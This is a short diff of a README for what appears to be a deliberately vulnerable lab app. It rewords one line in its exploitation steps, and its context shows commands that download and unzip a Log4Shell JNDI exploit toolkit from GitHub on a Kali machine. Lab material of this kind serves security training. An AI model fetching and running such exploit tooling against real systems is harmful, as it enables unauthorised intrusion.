@@ -40,7 +40,7 @@ docker run -p 8080:8080 --name vulnerable-app --rm vulnerable-app
 ## Exploitation
 ### Exploitation Steps
 
-On your Kali machine, download the exploit, unzip it, and run it
+On your Kali machine, download the exploit file, unzip it, and run it
 ```
 wget https://github.com/black9/Log4shell_JNDIExploit/raw/main/JNDIExploit.v1.2.zip
 unzip JNDIExploit.v1.2.zip
